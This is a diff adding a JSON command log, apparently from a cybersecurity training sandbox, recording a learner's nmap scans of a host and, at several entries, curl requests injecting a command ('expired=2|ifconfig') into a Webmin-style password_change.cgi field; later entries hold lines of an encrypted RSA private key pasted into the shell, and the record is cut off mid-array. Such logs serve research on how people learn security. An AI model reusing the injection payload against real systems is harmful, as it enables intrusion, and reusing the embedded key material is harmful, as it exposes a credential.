@@ -1,0 +1,1028 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-05-04_sandbox-647-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651646653.494,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmpa --help",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap --help",
+   "t_start": 6.289000034332275,
+   "t_enter": 6.289000034332275,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap 172.18.1.5",
+   "t_start": 37.88800001144409,
+   "t_enter": 37.88800001144409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap 172.18.1.5 -p",
+   "t_start": 80.44200015068054,
+   "t_enter": 80.44200015068054,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "nmap 172.18.1.5 -p10000",
+   "t_start": 160.5900001525879,
+   "t_enter": 160.5900001525879,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "nmap 172.18.1.5",
+   "t_start": 316.82999992370605,
+   "t_enter": 316.82999992370605,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap -sn 172.18.1.5",
+   "t_start": 325.63700008392334,
+   "t_enter": 325.63700008392334,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 356.2350001335144,
+   "t_enter": 356.2350001335144,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "nmap -sV -O 172.18.1.5",
+   "t_start": 362.9869999885559,
+   "t_enter": 362.9869999885559,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "sudo nmap -sV -O 172.18.1.5",
+   "t_start": 389.470999956131,
+   "t_enter": 389.470999956131,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nmap 172.18.1.5",
+   "t_start": 394.13499999046326,
+   "t_enter": 394.13499999046326,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nmap 172.18.1.5 -sV",
+   "t_start": 454.3070001602173,
+   "t_enter": 454.3070001602173,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "nmap 172.18.1.5 -sV",
+   "t_start": 471.595999956131,
+   "t_enter": 471.595999956131,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "nmap 172.18.1.5 -d",
+   "t_start": 501.25600004196167,
+   "t_enter": 501.25600004196167,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "nmap 172.18.1.5 -d -d",
+   "t_start": 534.0260000228882,
+   "t_enter": 534.0260000228882,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "nmap 172.18.1.5",
+   "t_start": 660.5810000896454,
+   "t_enter": 660.5810000896454,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "hosts",
+   "t_start": 670.9560000896454,
+   "t_enter": 670.9560000896454,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "msf",
+   "t_start": 679.7309999465942,
+   "t_enter": 679.7309999465942,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "nmap",
+   "t_start": 750.2480001449585,
+   "t_enter": 750.2480001449585,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 793.5050001144409,
+   "t_enter": 793.5050001144409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "nmap -sC 172.18.1.5 -p 22",
+   "t_start": 809.8389999866486,
+   "t_enter": 809.8389999866486,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "nmap 172.18.1.5",
+   "t_start": 813.4130001068115,
+   "t_enter": 813.4130001068115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "nmap -sC 172.18.1.5 -p 10000",
+   "t_start": 820.8340001106262,
+   "t_enter": 820.8340001106262,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "nmap -sV 172.18.1.5 -p 10000",
+   "t_start": 879.5550000667572,
+   "t_enter": 879.5550000667572,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "nmap 172.18.1.5 -sV -p 10000",
+   "t_start": 925.6000001430511,
+   "t_enter": 925.6000001430511,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "curl 172.18.1.5:100000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar'",
+   "t_start": 1883.4809999465942,
+   "t_enter": 1883.4809999465942,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "curl http://172.18.1.5:100000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar'",
+   "t_start": 1925.023999929428,
+   "t_enter": 1925.023999929428,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "curl 172.18.1.5:10000/password_change.cgi -d 'user=root&pam=&expired=2|ifconfig&old=foo&new1=bar&new2=bar'",
+   "t_start": 1959.5060000419617,
+   "t_enter": 1959.5060000419617,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "exit",
+   "t_start": 2355.2439999580383,
+   "t_enter": 2355.2439999580383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "msfconsole",
+   "t_start": 3981.9720001220703,
+   "t_enter": 3981.9720001220703,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ls",
+   "t_start": 3983.2490000724792,
+   "t_enter": 3983.2490000724792,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "echo -----BEGIN RSA PRIVATE KEY-----",
+   "t_start": 3989.0190000534058,
+   "t_enter": 3989.0190000534058,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "echo -----BEGIN RSA PRIVATE KEY-----",
+   "t_start": 3989.0620000362396,
+   "t_enter": 3989.0620000362396,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "Proc-Type: 4,ENCRYPTED",
+   "t_start": 3989.213000059128,
+   "t_enter": 3989.213000059128,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "Proc-Type: 4,ENCRYPTED",
+   "t_start": 3989.253000020981,
+   "t_enter": 3989.253000020981,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "DEK-Info: AES-128-CBC,48A98AC639005A4158AA7B9CEEF483C4",
+   "t_start": 3989.4049999713898,
+   "t_enter": 3989.4049999713898,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "DEK-Info: AES-128-CBC,48A98AC639005A4158AA7B9CEEF483C4",
+   "t_start": 3989.4509999752045,
+   "t_enter": 3989.4509999752045,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "DEK-Info: AES-128-CBC,48A98AC639005A4158AA7B9CEEF483C4",
+   "t_start": 3989.4880001544952,
+   "t_enter": 3989.4880001544952,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "DEK-Info: AES-128-CBC,48A98AC639005A4158AA7B9CEEF483C4",
+   "t_start": 3989.5299999713898,
+   "t_enter": 3989.5299999713898,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "Ps9uCxB/vjzzEwZU+BjohF/sb/kaa+thfeYki9iFGqVQpHbPhdZU7JO2rKTU3w4k",
+   "t_start": 3989.611000061035,
+   "t_enter": 3989.611000061035,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "Ps9uCxB/vjzzEwZU+BjohF/sb/kaa+thfeYki9iFGqVQpHbPhdZU7JO2rKTU3w4k",
+   "t_start": 3989.651999950409,
+   "t_enter": 3989.651999950409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "2OG1q9DAD07fQPpCmX5vqWAdmeaWq//2k3zRVsadFF3daPGjWs1f61j4/JqYBSDl",
+   "t_start": 3989.736000061035,
+   "t_enter": 3989.736000061035,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "2OG1q9DAD07fQPpCmX5vqWAdmeaWq//2k3zRVsadFF3daPGjWs1f61j4/JqYBSDl",
+   "t_start": 3989.7780001163483,
+   "t_enter": 3989.7780001163483,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "yeX8g98mtBLBas7bUFuo4jVroEUaoF0fpa0Up+mOAC3rY3tsprpfofQu+uoXaRRJ",
+   "t_start": 3989.986000061035,
+   "t_enter": 3989.986000061035,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "yeX8g98mtBLBas7bUFuo4jVroEUaoF0fpa0Up+mOAC3rY3tsprpfofQu+uoXaRRJ",
+   "t_start": 3990.0280001163483,
+   "t_enter": 3990.0280001163483,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "Bq2CuS5LcqbfVfl9737XeC+DNls/AmkLmYU/1NLKp1hWSpx0/dfJu725tDOtR6zB",
+   "t_start": 3990.111999988556,
+   "t_enter": 3990.111999988556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "Bq2CuS5LcqbfVfl9737XeC+DNls/AmkLmYU/1NLKp1hWSpx0/dfJu725tDOtR6zB",
+   "t_start": 3990.154000043869,
+   "t_enter": 3990.154000043869,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "9lS9eEPebv4V8mUNU+bsh5YQbVrVmryO9BRLBl4ZK82SO7tnyObpWfsa2jLGg4Mp",
+   "t_start": 3990.3659999370575,
+   "t_enter": 3990.3659999370575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "9lS9eEPebv4V8mUNU+bsh5YQbVrVmryO9BRLBl4ZK82SO7tnyObpWfsa2jLGg4Mp",
+   "t_start": 3990.40900015831,
+   "t_enter": 3990.40900015831,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "N/jFdUnWSkA2wEgzupDZmPU6jyJ/BosOxJVkih4oQB1s9BO+HzI7oA5sDfO/gw1R",
+   "t_start": 3990.492000102997,
+   "t_enter": 3990.492000102997,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "N/jFdUnWSkA2wEgzupDZmPU6jyJ/BosOxJVkih4oQB1s9BO+HzI7oA5sDfO/gw1R",
+   "t_start": 3990.53400015831,
+   "t_enter": 3990.53400015831,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "BdC2V8RnF8i8gwppc2eenbU/PIdDTu6M2LTO4aAM5wxwKXgkTdJuUxmNH4DCFgZ+",
+   "t_start": 3990.617000102997,
+   "t_enter": 3990.617000102997,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "BdC2V8RnF8i8gwppc2eenbU/PIdDTu6M2LTO4aAM5wxwKXgkTdJuUxmNH4DCFgZ+",
+   "t_start": 3990.6579999923706,
+   "t_enter": 3990.6579999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "/DJyNP3xqCknFLIVTBwVSsHqnHSN6ZCl8BteFdRsf6kAj6qm1/cAfL73otlGZyR7",
+   "t_start": 3990.7400000095367,
+   "t_enter": 3990.7400000095367,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "/DJyNP3xqCknFLIVTBwVSsHqnHSN6ZCl8BteFdRsf6kAj6qm1/cAfL73otlGZyR7",
+   "t_start": 3990.7880001068115,
+   "t_enter": 3990.7880001068115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "5PHI1jf+WoJVaRKQLzFfaMrY0rhU6TsQTYdm2QYcSszE1fhLdXGNKpathYz1sUhe",
+   "t_start": 3991.0039999485016,
+   "t_enter": 3991.0039999485016,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "5PHI1jf+WoJVaRKQLzFfaMrY0rhU6TsQTYdm2QYcSszE1fhLdXGNKpathYz1sUhe",
+   "t_start": 3991.0510001182556,
+   "t_enter": 3991.0510001182556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "RPbgJfB0PuzwpzcKesh5j+AnjKQjZcG1vHnrgvDFnd5VNOOrTzdUnMA0DwwVwm2S",
+   "t_start": 3991.2580001354218,
+   "t_enter": 3991.2580001354218,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "RPbgJfB0PuzwpzcKesh5j+AnjKQjZcG1vHnrgvDFnd5VNOOrTzdUnMA0DwwVwm2S",
+   "t_start": 3991.2969999313354,
+   "t_enter": 3991.2969999313354,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "vkjUvPbdIkQlNuBL0FWZl/2vHf/xWWex4Q0plLf7lRWJsCDtiKflKHL/SBFYVy0F",
+   "t_start": 3991.3819999694824,
+   "t_enter": 3991.3819999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "vkjUvPbdIkQlNuBL0FWZl/2vHf/xWWex4Q0plLf7lRWJsCDtiKflKHL/SBFYVy0F",
+   "t_start": 3991.4240000247955,
+   "t_enter": 3991.4240000247955,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "TwKMZJ4885lBJfN3AG9kj4azCLK6IcAuRoxTmAtYrntQWLtDCHyaCW6dZItCtQK2",
+   "t_start": 3991.646000146866,
+   "t_enter": 3991.646000146866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "TwKMZJ4885lBJfN3AG9kj4azCLK6IcAuRoxTmAtYrntQWLtDCHyaCW6dZItCtQK2",
+   "t_start": 3991.686000108719,
+   "t_enter": 3991.686000108719,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "pghYqk7inYawVLDG9f5ej+1MYQNfScZYpQ/IEH2jfbRgQsXj7zgtS9ewQoyqBY2o",
+   "t_start": 3991.7699999809265,
+   "t_enter": 3991.7699999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 64,
+   "text": "pghYqk7inYawVLDG9f5ej+1MYQNfScZYpQ/IEH2jfbRgQsXj7zgtS9ewQoyqBY2o",
+   "t_start": 3991.8120000362396,
+   "t_enter": 3991.8120000362396,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 65,
+   "text": "TC+mWTFkXW5YlN9Bu1uZ2CgYQJF0Dx1ns5x3IeF+U5z56KRqaKFJPfRQgTg62m7e",
+   "t_start": 3992.0220000743866,
+   "t_enter": 3992.0220000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 66,
+   "text": "TC+mWTFkXW5YlN9Bu1uZ2CgYQJF0Dx1ns5x3IeF+U5z56KRqaKFJPfRQgTg62m7e",
+   "t_start": 3992.0620000362396,
+   "t_enter": 3992.0620000362396,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 67,
+   "text": "0v/8aKPlPwfmS28OtxtE96zQI3SAAy7AdwkBepz5Pk9iotqIQPk5fY68wBG67v+a",
+   "t_start": 3992.1449999809265,
+   "t_enter": 3992.1449999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 68,
+   "text": "0v/8aKPlPwfmS28OtxtE96zQI3SAAy7AdwkBepz5Pk9iotqIQPk5fY68wBG67v+a",
+   "t_start": 3992.1879999637604,
+   "t_enter": 3992.1879999637604,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 69,
+   "text": "d712Dnn4OPYaqzMTyWz/dRiWcax9bFhNV+9Gp1OoA7hhBO5daLoul3EYx54vd8N3",
+   "t_start": 3992.271000146866,
+   "t_enter": 3992.271000146866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 70,
+   "text": "d712Dnn4OPYaqzMTyWz/dRiWcax9bFhNV+9Gp1OoA7hhBO5daLoul3EYx54vd8N3",
+   "t_start": 3992.3099999427795,
+   "t_enter": 3992.3099999427795,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 71,
+   "text": "qJkjc4ljMYr9wvRRcWEhlvQV6LTk2FiYOY4tjRneLXMfsb2BUwSFDXDwDL4zVF5X",
+   "t_start": 3992.516000032425,
+   "t_enter": 3992.516000032425,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 72,
+   "text": "qJkjc4ljMYr9wvRRcWEhlvQV6LTk2FiYOY4tjRneLXMfsb2BUwSFDXDwDL4zVF5X",
+   "t_start": 3992.555999994278,
+   "t_enter": 3992.555999994278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 73,
+   "text": "rk6oUkbp2aFy5SgMwdlm6tc5sHVHVOLTfeyv7AvRUOaGXbbrUBw1rxgswjSO4V5q",
+   "t_start": 3992.768000125885,
+   "t_enter": 3992.768000125885,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 74,
+   "text": "rk6oUkbp2aFy5SgMwdlm6tc5sHVHVOLTfeyv7AvRUOaGXbbrUBw1rxgswjSO4V5q",
+   "t_start": 3992.809000015259,
+   "t_enter": 3992.809000015259,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 75,
+   "text": "anC3ZW1EHY/nUmSq9myKG5rPdgFhqx7lPBb5eXSGcA+rFkxkQwbtROw73mu00IXl",
+   "t_start": 3992.896000146866,
+   "t_enter": 3992.896000146866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 76,
+   "text": "anC3ZW1EHY/nUmSq9myKG5rPdgFhqx7lPBb5eXSGcA+rFkxkQwbtROw73mu00IXl",
+   "t_start": 3992.936000108719,
+   "t_enter": 3992.936000108719,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 77,
+   "text": "FKuYCbpmfnY0ZBxR9NVh/kRpv5VI013Mwqk2lcuJTc+mjlHOymyXAhY02j218KSm",
+   "t_start": 3993.03400015831,
+   "t_enter": 3993.03400015831,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 78,
+   "text": "FKuYCbpmfnY0ZBxR9NVh/kRpv5VI013Mwqk2lcuJTc+mjlHOymyXAhY02j218KSm",
+   "t_start": 3993.069999933243,
+   "t_enter": 3993.069999933243,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 79,
+   "text": "TleEMFlW9oXD56B21kVdPDP9McdLgC9//2pSh8sI5kJEsNd294g8ju/dDNC5kybN",
+   "t_start": 3993.1530001163483,
+   "t_enter": 3993.1530001163483,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 80,
+   "text": "TleEMFlW9oXD56B21kVdPDP9McdLgC9//2pSh8sI5kJEsNd294g8ju/dDNC5kybN",
+   "t_start": 3993.194000005722,
+   "t_enter": 3993.194000005722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 81,
+   "text": "aqa9d+Nsbodr90LgBOFRdtxUeYihXLS2ZfXE5wYfTwX17ZIoFLuYamE6Og7AllVL",
+   "t_start": 3993.3949999809265,
+   "t_enter": 3993.3949999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 82,
+   "text": "aqa9d+Nsbodr90LgBOFRdtxUeYihXLS2ZfXE5wYfTwX17ZIoFLuYamE6Og7AllVL",
+   "t_start": 3993.436000108719,
+   "t_enter": 3993.436000108719,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 83,
+   "text": "uSoF68eAZXd6R9bL03s9HQvGkSZv8zaFlmK4wRVI5frYMlU5gzD5E/e6Id5X7uCQ",
+   "t_start": 3993.5230000019073,
+   "t_enter": 3993.5230000019073,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 84,
+   "text": "uSoF68eAZXd6R9bL03s9HQvGkSZv8zaFlmK4wRVI5frYMlU5gzD5E/e6Id5X7uCQ",
+   "t_start": 3993.5729999542236,
+   "t_enter": 3993.5729999542236,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 85,
+   "text": "touch key",
+   "t_start": 3999.963000059128,
+   "t_enter": 3999.963000059128,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 86,
+   "text": "nano micro key",
+   "t_start": 4044.141000032425,
+   "t_enter": 4044.141000032425,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 87,
+   "text": "ls",
+   "t_start": 4045.5629999637604,
+   "t_enter": 4045.5629999637604,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 88,
+   "text": "cat key",
+   "t_start": 4051.611000061035,
+   "t_enter": 4051.611000061035,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 89,
+   "text": "micro key",
+   "t_start": 4062.401000022888,
+   "t_enter": 4062.401000022888,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 90,
+   "text": "nano key",
+   "t_start": 4113.421000003815,
+   "t_enter": 4113.421000003815,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 91,
+   "text": "-----BEGIN RSA PRIVATE KEY-----",
+   "t_start": 4289.108999967575,
+   "t_enter": 4289.108999967575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 92,
+   "text": "-----BEGIN RSA PRIVATE KEY-----",
+   "t_start": 4289.147000074387,
+   "t_enter": 4289.147000074387,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 93,
+   "text": "Proc-Type: 4,ENCRYPTED",
+   "t_start": 4289.278000116348,
+   "t_enter": 4289.278000116348,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 94,
+   "text": "Proc-Type: 4,ENCRYPTED",
+   "t_start": 4289.319999933243,
+   "t_enter": 4289.319999933243,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 95,
+   "text": "DEK-Info: AES-128-CBC,48A98AC639005A4158AA7B9CEEF483C4",
+   "t_start": 4289.479000091553,
+   "t_enter": 4289.479000091553,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 96,
+   "text": "DEK-Info: AES-128-CBC,48A98AC639005A4158AA7B9CEEF483C4",
+   "t_start": 4289.5199999809265,
+   "t_enter": 4289.5199999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 97,
+   "text": "DEK-Info: AES-128-CBC,48A98AC639005A4158AA7B9CEEF483C4",
+   "t_start": 4289.561000108719,
+   "t_enter": 4289.561000108719,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 98,
+   "text": "DEK-Info: AES-128-CBC,48A98AC639005A4158AA7B9CEEF483C4",
+   "t_start": 4289.600000143051,
+   "t_enter": 4289.600000143051,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 99,
+   "text": "Ps9uCxB/vjzzEwZU+BjohF/sb/kaa+thfeYki9iFGqVQpHbPhdZU7JO2rKTU3w4k",
+   "t_start": 4289.680999994278,
+   "t_enter": 4289.680999994278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 100,
+   "text": "Ps9uCxB/vjzzEwZU+BjohF/sb/kaa+thfeYki9iFGqVQpHbPhdZU7JO2rKTU3w4k",
+   "t_start": 4289.720999956131,
+   "t_enter": 4289.720999956131,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 101,
+   "text": "2OG1q9DAD07fQPpCmX5vqWAdmeaWq//2k3zRVsadFF3daPGjWs1f61j4/JqYBSDl",
+   "t_start": 4289.7990000247955,
+   "t_enter": 4289.7990000247955,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 102,
+   "text": "2OG1q9DAD07fQPpCmX5vqWAdmeaWq//2k3zRVsadFF3daPGjWs1f61j4/JqYBSDl",
+   "t_start": 4289.838999986649,
+   "t_enter": 4289.838999986649,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 103,
+   "text": "yeX8g98mtBLBas7bUFuo4jVroEUaoF0fpa0Up+mOAC3rY3tsprpfofQu+uoXaRRJ",
+   "t_start": 4290.055999994278,
+   "t_enter": 4290.055999994278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 104,
+   "text": "yeX8g98mtBLBas7bUFuo4jVroEUaoF0fpa0Up+mOAC3rY3tsprpfofQu+uoXaRRJ",
+   "t_start": 4290.095999956131,
+   "t_enter": 4290.095999956131,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 105,
+   "text": "Bq2CuS5LcqbfVfl9737XeC+DNls/AmkLmYU/1NLKp1hWSpx0/dfJu725tDOtR6zB",
+   "t_start": 4290.177999973297,
+   "t_enter": 4290.177999973297,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 106,
+   "text": "Bq2CuS5LcqbfVfl9737XeC+DNls/AmkLmYU/1NLKp1hWSpx0/dfJu725tDOtR6zB",
+   "t_start": 4290.220999956131,
+   "t_enter": 4290.220999956131,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 107,
+   "text": "9lS9eEPebv4V8mUNU+bsh5YQbVrVmryO9BRLBl4ZK82SO7tnyObpWfsa2jLGg4Mp",
+   "t_start": 4290.430000066757,
+   "t_enter": 4290.430000066757,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 108,
+   "text": "9lS9eEPebv4V8mUNU+bsh5YQbVrVmryO9BRLBl4ZK82SO7tnyObpWfsa2jLGg4Mp",
+   "t_start": 4290.473000049591,
+   "t_enter": 4290.473000049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 109,
+   "text": "N/jFdUnWSkA2wEgzupDZmPU6jyJ/BosOxJVkih4oQB1s9BO+HzI7oA5sDfO/gw1R",
+   "t_start": 4290.549999952316,
+   "t_enter": 4290.549999952316,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
